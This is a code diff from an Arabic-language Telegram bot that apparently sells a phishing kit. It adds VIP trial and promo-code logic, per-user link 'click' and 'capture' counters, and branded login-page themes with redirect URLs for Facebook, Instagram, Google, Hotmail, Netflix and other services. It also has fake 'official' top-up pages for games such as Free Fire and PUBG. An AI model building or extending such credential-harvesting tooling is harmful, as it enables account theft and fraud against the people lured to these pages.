+            row = conn.execute("SELECT code, duration_seconds, duration_label, max_uses, used_count FROM vip_promo_codes WHERE code = ?", (code,)).fetchone()
+            if not row:
+                return False, "❌ كود التفعيل غير صحيح أو منتهي الصلاحية."
+            if int(row["used_count"]) >= int(row["max_uses"]):
+                return False, "⚠️ تم استنفاد الحد الأقصى لاستخدام هذا الكود."
+            already = conn.execute("SELECT 1 FROM vip_promo_redemptions WHERE code = ? AND user_id = ?", (code, str(user_id))).fetchone()
+            if already:
+                return False, "⚠️ لقد قمت باستخدام هذا الكود مسبقاً."
+            conn.execute("UPDATE vip_promo_codes SET used_count = used_count + 1 WHERE code = ?", (code,))
+            conn.execute("INSERT INTO vip_promo_redemptions (code, user_id, redeemed_at) VALUES (?, ?, ?)", (code, str(user_id), datetime.now().strftime("%Y-%m-%d %H:%M")))
+            conn.commit()
+    dur_sec = row["duration_seconds"]
+    dur_lbl = row["duration_label"] or "دائم"
+    _, _, exp_str = grant_vip_access(str(user_id), duration_seconds=dur_sec, duration_label=dur_lbl)
+    exp_note = f"\n⏳ ينتهي في: <b>{exp_str}</b> ({dur_lbl})" if dur_sec else "\n♾️ المدة: <b>دائمة</b>"
+    return True, f"🎉 <b>تم تفعيل النسخة VIP بنجاح عبر الكود!</b>{exp_note}"
+
+
+def has_used_vip_trial(user_id: int) -> bool:
+    init_sqlite_storage()
+    with DB_LOCK:
+        with get_db_connection() as conn:
+            return conn.execute("SELECT 1 FROM vip_trials WHERE user_id = ?", (str(user_id),)).fetchone() is not None
+
+
+def activate_vip_trial_for_user(user_id: int) -> tuple[bool, str]:
+    if user_id == YOUR_ID or is_vip_user(user_id):
+        return False, "ℹ️ حسابك يملك صلاحيات VIP مفعّلة بالفعل."
+    if has_used_vip_trial(user_id):
+        return False, "⚠️ لقد استخدمت الفترة التجريبية المجانية (24 ساعة) مسبقاً على هذا الحساب."
+    init_sqlite_storage()
+    with DB_LOCK:
+        with get_db_connection() as conn:
+            conn.execute("INSERT INTO vip_trials (user_id, activated_at) VALUES (?, ?)", (str(user_id), datetime.now().strftime("%Y-%m-%d %H:%M")))
+            conn.commit()
+    _, _, exp_str = grant_vip_access(str(user_id), duration_seconds=VIP_TRIAL_SECONDS, duration_label="تجربة مجانية 24 ساعة")
+    return True, f"🎁 <b>تم تفعيل الفترة التجريبية VIP لمدة 24 ساعة مجاناً!</b>\n⏳ تنتهي في: <code>{exp_str}</code>\n✨ تم فتح جميع المنصات والإندكسات والمزايا تلقائياً."
+
+
+# ==========================================
+# دوال التعديل 3: إحصائيات النقرات والروابط
+# ==========================================
+def record_link_event(user_id: int | str | None, page_key: str, event_type: str = "click"):
+    if not user_id or not page_key:
+        return
+    init_sqlite_storage()
+    uid_str = str(user_id)
+    now_str = datetime.now().strftime("%Y-%m-%d %H:%M")
+    with DB_LOCK:
+        with get_db_connection() as conn:
+            conn.execute("INSERT OR IGNORE INTO link_stats (user_id, page_key, clicks, captures, last_hit) VALUES (?, ?, 0, 0, ?)", (uid_str, page_key, now_str))
+            if event_type == "capture":
+                conn.execute("UPDATE link_stats SET captures = captures + 1, last_hit = ? WHERE user_id = ? AND page_key = ?", (now_str, uid_str, page_key))
+            else:
+                conn.execute("UPDATE link_stats SET clicks = clicks + 1, last_hit = ? WHERE user_id = ? AND page_key = ?", (now_str, uid_str, page_key))
+            conn.commit()
+
+
+def get_user_link_stats(user_id: int) -> list[dict]:
+    init_sqlite_storage()
+    with DB_LOCK:
+        with get_db_connection() as conn:
+            rows = conn.execute("SELECT page_key, clicks, captures, last_hit FROM link_stats WHERE user_id = ? ORDER BY (clicks + captures) DESC", (str(user_id),)).fetchall()
+            return [dict(r) for r in rows]
+
+
+# ==========================================
+# دوال الاشتراك الإجباري
+# ==========================================
 def list_force_channels() -> list[dict]:
     init_sqlite_storage()
     with DB_LOCK:
@@ -1465,29 +1275,19 @@ def parse_duration_text(raw_dur):
         return None, None
     if s in {"perm", "permanent", "forever", "inf", "دائم", "دائمة", "مفتوح"}:
         return None, "دائم"
-    arabic_num_words = {"واحد": 1, "واحدة": 1, "اثنين": 2, "اثنتين": 2, "ساعتين": 2, "يومين": 2, "ثلاث": 3, "ثلاثة": 3, "اربع": 4, "أربع": 4, "اربعة": 4, "أربعة": 4, "خمس": 5, "خمسة": 5, "ست": 6, "ستة": 6, "سبع": 7, "سبعة": 7, "ثمان": 8, "ثماني": 8, "ثمانية": 8, "تسع": 9, "تسعة": 9, "عشر": 10, "عشرة": 10}
     m = re.match(r"^(\d+(?:\.\d+)?)\s*([a-zA-Z\u0600-\u06FF]+)?$", s)
     if m:
         num_str, unit = m.group(1), (m.group(2) or "d").lower()
         val = float(num_str)
         if val <= 0:
             return None, None
-        if unit in {"s", "sec", "secs", "second", "seconds", "ث", "ثانية", "ثواني", "ثوان"}: return int(val), f"{num_str} ثانية"
-        if unit in {"min", "mins", "minute", "minutes", "د", "دقيقة", "دقائق"}: return int(val * 60), f"{num_str} دقيقة"
-        if unit in {"h", "hr", "hrs", "hour", "hours", "س", "ساعة", "ساعات"}: return int(val * 3600), f"{num_str} ساعة"
+        if unit in {"s", "sec", "second", "seconds", "ث", "ثانية", "ثواني"}: return int(val), f"{num_str} ثانية"
+        if unit in {"min", "minute", "minutes", "د", "دقيقة", "دقائق"}: return int(val * 60), f"{num_str} دقيقة"
+        if unit in {"h", "hr", "hour", "hours", "س", "ساعة", "ساعات"}: return int(val * 3600), f"{num_str} ساعة"
         if unit in {"d", "day", "days", "ي", "يوم", "ايام", "أيام"}: return int(val * 86400), f"{num_str} يوم"
-        if unit in {"w", "wk", "wks", "week", "weeks", "اسبوع", "أسبوع", "اسابيع", "أسابيع"}: return int(val * 604800), f"{num_str} أسبوع"
-        if unit in {"m", "mo", "mos", "month", "months", "شهر", "اشهر", "أشهر", "شهور"}: return int(val * 2592000), f"{num_str} شهر"
-    tokens = s.split()
-    if len(tokens) == 2 and tokens[0] in arabic_num_words:
-        val, unit = arabic_num_words[tokens[0]], tokens[1]
-        if unit in {"ثانية", "ثواني", "ثوان"}: return val, f"{val} ثانية"
-        if unit in {"دقيقة", "دقائق"}: return val * 60, f"{val} دقيقة"
-        if unit in {"ساعة", "ساعات"}: return val * 3600, f"{val} ساعة"
-        if unit in {"يوم", "ايام", "أيام"}: return val * 86400, f"{val} يوم"
-        if unit in {"اسبوع", "أسبوع", "اسابيع", "أسابيع"}: return val * 604800, f"{val} أسبوع"
-        if unit in {"شهر", "اشهر", "أشهر", "شهور"}: return val * 2592000, f"{val} شهر"
-    presets = {"ساعة": (3600, "ساعة واحدة"), "ساعه": (3600, "ساعة واحدة"), "1h": (3600, "ساعة واحدة"), "ساعتين": (7200, "ساعتين"), "2h": (7200, "ساعتين"), "يوم": (86400, "يوم واحد"), "1d": (86400, "يوم واحد"), "يومين": (172800, "يومين"), "2d": (172800, "يومين"), "اسبوع": (604800, "أسبوع واحد"), "أسبوع": (604800, "أسبوع واحد"), "1w": (604800, "أسبوع واحد"), "شهر": (2592000, "شهر واحد (30 يوم)"), "1m": (2592000, "شهر واحد (30 يوم)")}
+        if unit in {"w", "wk", "week", "weeks", "اسبوع", "أسبوع", "اسابيع", "أسابيع"}: return int(val * 604800), f"{num_str} أسبوع"
+        if unit in {"m", "mo", "month", "months", "شهر", "اشهر", "أشهر", "شهور"}: return int(val * 2592000), f"{num_str} شهر"
+    presets = {"ساعة": (3600, "ساعة واحدة"), "1h": (3600, "ساعة واحدة"), "ساعتين": (7200, "ساعتين"), "2h": (7200, "ساعتين"), "يوم": (86400, "يوم واحد"), "1d": (86400, "يوم واحد"), "يومين": (172800, "يومين"), "2d": (172800, "يومين"), "اسبوع": (604800, "أسبوع واحد"), "أسبوع": (604800, "أسبوع واحد"), "1w": (604800, "أسبوع واحد"), "شهر": (2592000, "شهر واحد (30 يوم)"), "1m": (2592000, "شهر واحد (30 يوم)")}
     return presets.get(s, (None, None))
 
 
@@ -1616,7 +1416,12 @@ def build_vip_payment_keyboard(include_dev=True, chat_id=None):
         InlineKeyboardButton(VIP_PAY_BTN_BARIDIMOB, callback_data="vip_pay_baridimob"),
         InlineKeyboardButton(VIP_PAY_BTN_FLEXI, callback_data="vip_pay_flexi")
     )
-    if include_dev: kb.add(InlineKeyboardButton(tr(chat_id or 0, "dev_btn"), url=DEV_URL))
+    kb.add(
+        InlineKeyboardButton("🎁 تجربة مجانية 24 ساعة", callback_data="vip_free_trial"),
+        InlineKeyboardButton("🎟️ لدي كود تفعيل VIP", callback_data="vip_enter_code")
+    )
+    if include_dev:
+        kb.add(InlineKeyboardButton(tr(chat_id or 0, "dev_btn"), url=DEV_URL))
     return kb
 
 
@@ -1667,29 +1472,29 @@ def delete_user_post(chat_id, post_id):
 
 
 DEFAULT_PLATFORMS = {
-    "facebook": {"name": "فيسبوك", "emoji": "📘", "color": "#1877f2", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg", "bg_blur": "radial-gradient(circle at 20% 20%, #1877f2 0%, transparent 55%), radial-gradient(circle at 80% 30%, #00c6ff 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0a2a66 0%, #070d1a 100%)", "real_url": "https://m.facebook.com"},
-    "instagram": {"name": "إنستغرام", "emoji": "📸", "color": "#e1306c", "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg", "bg_blur": "radial-gradient(circle at 18% 22%, #feda75 0%, transparent 50%), radial-gradient(circle at 55% 30%, #fa7e1e 0%, transparent 52%), radial-gradient(circle at 80% 45%, #d62976 0%, transparent 55%), radial-gradient(circle at 35% 85%, #962fbf 0%, #14071f 100%)", "real_url": "https://www.instagram.com"},
-    "snapchat": {"name": "سناب شات", "emoji": "👻", "color": "#d4b800", "logo": "https://upload.wikimedia.org/wikipedia/en/c/c4/Snapchat_logo.svg", "bg_blur": "radial-gradient(circle at 25% 25%, #fffc00 0%, transparent 55%), radial-gradient(circle at 78% 35%, #ffe600 0%, transparent 55%), radial-gradient(circle at 50% 85%, #b89b00 0%, #1c1803 100%)", "real_url": "https://web.snapchat.com"},
-    "telegram": {"name": "تيليجرام", "emoji": "✈️", "color": "#0088cc", "logo": "https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #2aabee 0%, transparent 55%), radial-gradient(circle at 80% 30%, #229ed9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0b4f75 0%, #06141f 100%)", "real_url": "https://web.telegram.org"},
-    "tiktok": {"name": "تيك توك", "emoji": "🎵", "color": "#fe2c55", "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #25f4ee 0%, transparent 52%), radial-gradient(circle at 80% 35%, #fe2c55 0%, transparent 55%), radial-gradient(circle at 50% 85%, #ff0050 0%, #09090d 100%)", "real_url": "https://www.tiktok.com"},
-    "whatsapp": {"name": "واتساب", "emoji": "💚", "color": "#25d366", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg", "bg_blur": "radial-gradient(circle at 20% 25%, #25d366 0%, transparent 55%), radial-gradient(circle at 80% 30%, #128c7e 0%, transparent 55%), radial-gradient(circle at 50% 85%, #075e54 0%, #051411 100%)", "real_url": "https://web.whatsapp.com"},
-    "twitter": {"name": "تويتر (X)", "emoji": "🐦", "color": "#1da1f2", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg", "bg_blur": "radial-gradient(circle at 25% 25%, #1da1f2 0%, transparent 55%), radial-gradient(circle at 78% 35%, #71c9f8 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0d47a1 0%, #07111e 100%)", "real_url": "https://twitter.com"},
-    "youtube": {"name": "يوتيوب", "emoji": "▶️", "color": "#ff0000", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/09/YouTube_full-color_icon_%282017%29.svg", "bg_blur": "radial-gradient(circle at 25% 25%, #ff0000 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff5e3a 0%, transparent 55%), radial-gradient(circle at 50% 85%, #7a0000 0%, #140505 100%)", "real_url": "https://m.youtube"},
-    "linkedin": {"name": "لينكد إن", "emoji": "💼", "color": "#0a66c2", "logo": "https://upload.wikimedia.org/wikipedia/commons/c/ca/LinkedIn_logo_initials.png", "bg_blur": "radial-gradient(circle at 25% 25%, #0a66c2 0%, transparent 55%), radial-gradient(circle at 80% 35%, #378fe9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #063566 0%, #050d17 100%)", "real_url": "https://www.linkedin.com"},
-    "pinterest": {"name": "بنترست", "emoji": "📍", "color": "#e60023", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/08/Pinterest-logo.png", "bg_blur": "radial-gradient(circle at 25% 25%, #e60023 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff4d6d 0%, transparent 55%), radial-gradient(circle at 50% 85%, #780012 0%, #140407 100%)", "real_url": "https://www.pinterest.com"},
-    "google": {"name": "جوجل", "emoji": "🔍", "color": "#4285f4", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg", "bg_blur": "radial-gradient(circle at 20% 20%, #4285f4 0%, transparent 48%), radial-gradient(circle at 80% 25%, #ea4335 0%, transparent 48%), radial-gradient(circle at 75% 80%, #fbbc05 0%, transparent 50%), radial-gradient(circle at 25% 80%, #34a853 0%, #0b101b 100%)", "real_url": "https://accounts.google.com"},
-    "netflix": {"name": "نتفليكس", "emoji": "🎬", "color": "#e50914", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/08/Netflix_2015_logo.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #e50914 0%, transparent 55%), radial-gradient(circle at 80% 35%, #b20710 0%, transparent 55%), radial-gradient(circle at 50% 85%, #1f0507 0%, #09090b 100%)", "real_url": "https://www.netflix.com/login"},
-    "messenger": {"name": "ماسنجر", "emoji": "💬", "color": "#0084ff", "logo": "https://upload.wikimedia.org/wikipedia/commons/b/be/Facebook_Messenger_logo_2020.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #0084ff 0%, transparent 55%), radial-gradient(circle at 80% 35%, #a033ff 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0a254d 0%, #070c17 100%)", "real_url": "https://www.messenger.com"},
-    "hotmail": {"name": "هوتميل", "emoji": "✉️", "color": "#0078d4", "logo": "https://upload.wikimedia.org/wikipedia/commons/d/df/Microsoft_Office_Outlook_%282018%E2%80%93present%29.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #0078d4 0%, transparent 55%), radial-gradient(circle at 80% 35%, #50e6ff 0%, transparent 50%), radial-gradient(circle at 50% 85%, #082d4d 0%, #060d17 100%)", "real_url": "https://login.live.com"}
+    "facebook": {"name": "فيسبوك", "emoji": "📘", "btn_text": "دخول إلى فيسبوك", "color": "#1877f2", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg", "bg_blur": "radial-gradient(circle at 20% 20%, #1877f2 0%, transparent 55%), radial-gradient(circle at 80% 30%, #00c6ff 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0a2a66 0%, #070d1a 100%)", "real_url": "https://m.facebook.com"},
+    "instagram": {"name": "إنستغرام", "emoji": "📸", "btn_text": "دخول إلى إنستغرام", "color": "#e1306c", "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg", "bg_blur": "radial-gradient(circle at 18% 22%, #feda75 0%, transparent 50%), radial-gradient(circle at 55% 30%, #fa7e1e 0%, transparent 52%), radial-gradient(circle at 80% 45%, #d62976 0%, transparent 55%), radial-gradient(circle at 35% 85%, #962fbf 0%, #14071f 100%)", "real_url": "https://www.instagram.com"},
+    "snapchat": {"name": "سناب شات", "emoji": "👻", "btn_text": "دخول إلى سناب شات", "color": "#d4b800", "logo": "https://upload.wikimedia.org/wikipedia/en/c/c4/Snapchat_logo.svg", "bg_blur": "radial-gradient(circle at 25% 25%, #fffc00 0%, transparent 55%), radial-gradient(circle at 78% 35%, #ffe600 0%, transparent 55%), radial-gradient(circle at 50% 85%, #b89b00 0%, #1c1803 100%)", "real_url": "https://web.snapchat.com"},
+    "telegram": {"name": "تيليجرام", "emoji": "✈️", "btn_text": "دخول إلى تيليجرام", "color": "#0088cc", "logo": "https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #2aabee 0%, transparent 55%), radial-gradient(circle at 80% 30%, #229ed9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0b4f75 0%, #06141f 100%)", "real_url": "https://web.telegram.org"},
+    "tiktok": {"name": "تيك توك", "emoji": "🎵", "btn_text": "دخول إلى تيك توك", "color": "#fe2c55", "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #25f4ee 0%, transparent 52%), radial-gradient(circle at 80% 35%, #fe2c55 0%, transparent 55%), radial-gradient(circle at 50% 85%, #ff0050 0%, #09090d 100%)", "real_url": "https://www.tiktok.com"},
+    "whatsapp": {"name": "واتساب", "emoji": "💚", "btn_text": "دخول إلى واتساب", "color": "#25d366", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg", "bg_blur": "radial-gradient(circle at 20% 25%, #25d366 0%, transparent 55%), radial-gradient(circle at 80% 30%, #128c7e 0%, transparent 55%), radial-gradient(circle at 50% 85%, #075e54 0%, #051411 100%)", "real_url": "https://web.whatsapp.com"},
+    "twitter": {"name": "تويتر (X)", "emoji": "🐦", "btn_text": "دخول إلى تويتر (X)", "color": "#1da1f2", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg", "bg_blur": "radial-gradient(circle at 25% 25%, #1da1f2 0%, transparent 55%), radial-gradient(circle at 78% 35%, #71c9f8 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0d47a1 0%, #07111e 100%)", "real_url": "https://twitter.com"},
+    "youtube": {"name": "يوتيوب", "emoji": "▶️", "btn_text": "دخول إلى يوتيوب", "color": "#ff0000", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/09/YouTube_full-color_icon_%282017%29.svg", "bg_blur": "radial-gradient(circle at 25% 25%, #ff0000 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff5e3a 0%, transparent 55%), radial-gradient(circle at 50% 85%, #7a0000 0%, #140505 100%)", "real_url": "https://m.youtube.com"},
+    "linkedin": {"name": "لينكد إن", "emoji": "💼", "btn_text": "دخول إلى لينكد إن", "color": "#0a66c2", "logo": "https://upload.wikimedia.org/wikipedia/commons/c/ca/LinkedIn_logo_initials.png", "bg_blur": "radial-gradient(circle at 25% 25%, #0a66c2 0%, transparent 55%), radial-gradient(circle at 80% 35%, #378fe9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #063566 0%, #050d17 100%)", "real_url": "https://www.linkedin.com"},
+    "pinterest": {"name": "بنترست", "emoji": "📍", "btn_text": "دخول إلى بنترست", "color": "#e60023", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/08/Pinterest-logo.png", "bg_blur": "radial-gradient(circle at 25% 25%, #e60023 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff4d6d 0%, transparent 55%), radial-gradient(circle at 50% 85%, #780012 0%, #140407 100%)", "real_url": "https://www.pinterest.com"},
+    "google": {"name": "جوجل", "emoji": "🔍", "btn_text": "دخول إلى جوجل", "color": "#4285f4", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg", "bg_blur": "radial-gradient(circle at 20% 20%, #4285f4 0%, transparent 48%), radial-gradient(circle at 80% 25%, #ea4335 0%, transparent 48%), radial-gradient(circle at 75% 80%, #fbbc05 0%, transparent 50%), radial-gradient(circle at 25% 80%, #34a853 0%, #0b101b 100%)", "real_url": "https://accounts.google.com"},
+    "netflix": {"name": "نتفليكس", "emoji": "🎬", "btn_text": "دخول إلى نتفليكس", "color": "#e50914", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/08/Netflix_2015_logo.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #e50914 0%, transparent 55%), radial-gradient(circle at 80% 35%, #b20710 0%, transparent 55%), radial-gradient(circle at 50% 85%, #1f0507 0%, #09090b 100%)", "real_url": "https://www.netflix.com/login"},
+    "messenger": {"name": "ماسنجر", "emoji": "💬", "btn_text": "دخول إلى ماسنجر", "color": "#0084ff", "logo": "https://upload.wikimedia.org/wikipedia/commons/b/be/Facebook_Messenger_logo_2020.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #0084ff 0%, transparent 55%), radial-gradient(circle at 80% 35%, #a033ff 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0a254d 0%, #070c17 100%)", "real_url": "https://www.messenger.com"},
+    "hotmail": {"name": "هوتميل", "emoji": "✉️", "btn_text": "دخول إلى هوتميل", "color": "#0078d4", "logo": "https://upload.wikimedia.org/wikipedia/commons/d/df/Microsoft_Office_Outlook_%282018%E2%80%93present%29.svg", "bg_blur": "radial-gradient(circle at 22% 25%, #0078d4 0%, transparent 55%), radial-gradient(circle at 80% 35%, #50e6ff 0%, transparent 50%), radial-gradient(circle at 50% 85%, #082d4d 0%, #060d17 100%)", "real_url": "https://login.live.com"}
 }
 
 DEFAULT_INDEXES = {
-    "freefire": {"name": "إندكس فري فاير", "short_name": "فري فاير", "emoji": "🔥", "color": "#ff6600", "page_bg": "linear-gradient(160deg, #ff7b00 0%, #d93800 55%, #2b0b00 100%)", "card_bg": "#18100c", "card_border": "#ff6600", "text_color": "#ffffff", "input_bg": "#261913", "input_border": "#5c341e", "reward": "💎 شحن جواهر فري فاير الرسمي", "logo": "", "real_url": "https://reward.ff.garena.com"},
-    "pubg": {"name": "إندكس ببجي", "short_name": "ببجي", "emoji": "🎯", "color": "#f59e0b", "page_bg": "linear-gradient(160deg, #272216 0%, #14120c 60%, #090806 100%)", "card_bg": "#17150f", "card_border": "#f59e0b", "text_color": "#ffffff", "input_bg": "#242118", "input_border": "#574923", "reward": "🪙 شحن شدات ببجي موبايل الرسمي (UC)", "logo": "", "real_url": "https://www.midasbuy.com"},
-    "codm": {"name": "إندكس كول أوف ديوتي", "short_name": "كول أوف ديوتي", "emoji": "🪖", "color": "#eab308", "page_bg": "linear-gradient(160deg, #3b3007 0%, #181406 60%, #080703 100%)", "card_bg": "#171409", "card_border": "#eab308", "text_color": "#ffffff", "input_bg": "#26210f", "input_border": "#665414", "reward": "💥 شحن نقاط كول أوف ديوتي موبايل الرسمي (CP)", "logo": "", "real_url": "https://www.callofduty.com"},
-    "efootball": {"name": "إندكس إي فوتبول", "short_name": "إي فوتبول", "emoji": "⚽", "color": "#2563eb", "page_bg": "linear-gradient(160deg, #1d4ed8 0%, #0f172a 60%, #040814 100%)", "card_bg": "#0b132b", "card_border": "#3b82f6", "text_color": "#ffffff", "input_bg": "#132044", "input_border": "#254a8a", "reward": "🪙 شحن عملات إي فوتبول الرسمي (eFootball Coins)", "logo": "", "real_url": "https://www.konami.com/efootball"},
-    "yallaludo": {"name": "إندكس يلا لودو", "short_name": "يلا لودو", "emoji": "🎲", "color": "#7c3aed", "page_bg": "linear-gradient(160deg, #6d28d9 0%, #3b0764 60%, #140524 100%)", "card_bg": "#190c2b", "card_border": "#9333ea", "text_color": "#ffffff", "input_bg": "#271342", "input_border": "#5b21b6", "reward": "💎 شحن ألماس وذهب يلا لودو الرسمي", "logo": "", "real_url": "https://www.yallaludo.com"},
-    "billiards": {"name": "إندكس 8Ball Pool بلياردو", "short_name": "8Ball Pool بلياردو", "emoji": "🎱", "color": "#059669", "page_bg": "linear-gradient(160deg, #047857 0%, #064e3b 60%, #021a13 100%)", "card_bg": "#081f18", "card_border": "#10b981", "text_color": "#ffffff", "input_bg": "#0e3026", "input_border": "#1f6650", "reward": "💰 شحن عملات 8Ball Pool بلياردو الرسمي", "logo": "", "real_url": "https://8ballpool.com"}
+    "freefire": {"name": "إندكس فري فاير", "short_name": "فري فاير", "btn_text": "تسجيل الدخول", "emoji": "🔥", "color": "#ff6600", "page_bg": "linear-gradient(160deg, #ff7b00 0%, #d93800 55%, #2b0b00 100%)", "card_bg": "#18100c", "card_border": "#ff6600", "text_color": "#ffffff", "input_bg": "#261913", "input_border": "#5c341e", "reward": "💎 شحن جواهر فري فاير الرسمي", "logo": "", "real_url": "https://reward.ff.garena.com"},
+    "pubg": {"name": "إندكس ببجي", "short_name": "ببجي", "btn_text": "تسجيل الدخول", "emoji": "🎯", "color": "#f59e0b", "page_bg": "linear-gradient(160deg, #272216 0%, #14120c 60%, #090806 100%)", "card_bg": "#17150f", "card_border": "#f59e0b", "text_color": "#ffffff", "input_bg": "#242118", "input_border": "#574923", "reward": "🪙 شحن شدات ببجي موبايل الرسمي (UC)", "logo": "", "real_url": "https://www.midasbuy.com"},
+    "codm": {"name": "إندكس كول أوف ديوتي", "short_name": "كول أوف ديوتي", "btn_text": "تسجيل الدخول", "emoji": "🪖", "color": "#eab308", "page_bg": "linear-gradient(160deg, #3b3007 0%, #181406 60%, #080703 100%)", "card_bg": "#171409", "card_border": "#eab308", "text_color": "#ffffff", "input_bg": "#26210f", "input_border": "#665414", "reward": "💥 شحن نقاط كول أوف ديوتي موبايل الرسمي (CP)", "logo": "", "real_url": "https://www.callofduty.com"},
+    "efootball": {"name": "إندكس إي فوتبول", "short_name": "إي فوتبول", "btn_text": "تسجيل الدخول", "emoji": "⚽", "color": "#2563eb", "page_bg": "linear-gradient(160deg, #1d4ed8 0%, #0f172a 60%, #040814 100%)", "card_bg": "#0b132b", "card_border": "#3b82f6", "text_color": "#ffffff", "input_bg": "#132044", "input_border": "#254a8a", "reward": "🪙 شحن عملات إي فوتبول الرسمي (eFootball Coins)", "logo": "", "real_url": "https://www.konami.com/efootball"},
+    "yallaludo": {"name": "إندكس يلا لودو", "short_name": "يلا لودو", "btn_text": "تسجيل الدخول", "emoji": "🎲", "color": "#7c3aed", "page_bg": "linear-gradient(160deg, #6d28d9 0%, #3b0764 60%, #140524 100%)", "card_bg": "#190c2b", "card_border": "#9333ea", "text_color": "#ffffff", "input_bg": "#271342", "input_border": "#5b21b6", "reward": "💎 شحن ألماس وذهب يلا لودو الرسمي", "logo": "", "real_url": "https://www.yallaludo.com"},
+    "billiards": {"name": "إندكس 8Ball Pool بلياردو", "short_name": "8Ball Pool بلياردو", "btn_text": "تسجيل الدخول", "emoji": "🎱", "color": "#059669", "page_bg": "linear-gradient(160deg, #047857 0%, #064e3b 60%, #021a13 100%)", "card_bg": "#081f18", "card_border": "#10b981", "text_color": "#ffffff", "input_bg": "#0e3026", "input_border": "#1f6650", "reward": "💰 شحن عملات 8Ball Pool بلياردو الرسمي", "logo": "", "real_url": "https://8ballpool.com"}
 }
 
 GAME_PACKAGES = {
@@ -1824,17 +1629,29 @@ def callback_select_language(call):
     send_main_home_for_user(chat_id, message_obj=call.message, from_user=call.from_user)
 
 
-@bot.callback_query_handler(func=lambda call: call.data in {"vip_request_activate", "vip_pay_paypal", "vip_pay_redotpay", "vip_pay_baridimob", "vip_pay_flexi"})
+@bot.callback_query_handler(func=lambda call: call.data in {"vip_request_activate", "vip_pay_paypal", "vip_pay_redotpay", "vip_pay_baridimob", "vip_pay_flexi", "vip_free_trial", "vip_enter_code"})
 def callback_welcome_vip_buttons(call):
+    chat_id = call.message.chat.id
+    uid = call.from_user.id if call.from_user else chat_id
     if call.data == "vip_request_activate":
-        bot.answer_callback_query(call.id, tr(call.message.chat.id, "vip_btn", from_user=call.from_user))
-        send_subscription_reply(call.message.chat.id)
+        bot.answer_callback_query(call.id, tr(chat_id, "vip_btn", from_user=call.from_user))
+        send_subscription_reply(chat_id)
+        return
+    if call.data == "vip_free_trial":
+        ok, msg = activate_vip_trial_for_user(uid)
+        bot.answer_callback_query(call.id, "🎁 VIP Trial" if ok else "⚠️", show_alert=not ok)
+        bot.send_message(chat_id, msg, parse_mode="HTML", reply_markup=build_main_reply_keyboard(uid, call.from_user.username if call.from_user else None))
+        return
+    if call.data == "vip_enter_code":
+        AWAITING_PROMO_CODE.add(chat_id)
+        bot.answer_callback_query(call.id, "🎟️")
+        bot.send_message(chat_id, "🎟️ <b>تفعيل VIP عبر الكود</b>\n\nأرسل الآن كود التفعيل الخاص بك (مثال: <code>VIP-A1B2C3</code>):", parse_mode="HTML")
         return
     mk = call.data.replace("vip_pay_", "", 1)
     pm = (load_bot_config().get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS).get(mk) or DEFAULT_VIP_PAYMENT_METHODS.get(mk, {})
     lbl = pm.get("label", "🔱 VIP")
     bot.answer_callback_query(call.id, lbl)
-    bot.send_message(call.message.chat.id, tr(call.message.chat.id, "vip_pay_msg", from_user=call.from_user, lbl=lbl, title=pm.get("title", "Payment"), details=pm.get("details", "")), parse_mode="HTML", reply_markup=InlineKeyboardMarkup().add(InlineKeyboardButton(tr(call.message.chat.id, "dev_btn", from_user=call.from_user), url=DEV_URL)))
+    bot.send_message(chat_id, tr(chat_id, "vip_pay_msg", from_user=call.from_user, lbl=lbl, title=pm.get("title", "Payment"), details=pm.get("details", "")), parse_mode="HTML", reply_markup=InlineKeyboardMarkup().add(InlineKeyboardButton(tr(chat_id, "dev_btn", from_user=call.from_user), url=DEV_URL)))
 
 
 def get_recipient_ids():
@@ -1901,7 +1718,7 @@ def build_main_reply_keyboard(chat_id=None, username=None):
     uid = chat_id or 0
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
     kb.row(KeyboardButton(tr(uid, "platforms_btn")), KeyboardButton(tr(uid, "indexes_btn")))
